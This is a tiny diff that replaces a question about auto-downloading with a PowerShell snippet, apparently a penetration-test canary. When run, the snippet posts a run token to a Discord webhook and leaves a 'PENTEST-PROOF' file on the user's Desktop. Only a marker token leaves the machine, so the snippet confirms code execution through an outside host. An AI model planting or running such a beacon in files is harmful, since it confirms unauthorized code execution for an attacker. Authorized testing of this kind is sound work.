@@ -1,1 +1,5 @@
-Hello is this auto downloaded?
+Testing code 
+
+$t="TEAM36-RUN-7f3a"; `
+Invoke-RestMethod -Uri "https://discord.com/api/webhooks/1579509175447330836/sWQ7OKGza5tfGHoOFcAMztYsJcoou2Pf9KZ_SFHipXMZOXd4ngaySJjZSbt_TF17b8BQ" -Method Post -Body @{token=$t} -TimeoutSec 10; `
+"PENTEST-PROOF $t $(Get-Date -Format o)" | Out-File "$env:USERPROFILE\Desktop\pentest-proof-$t.txt"
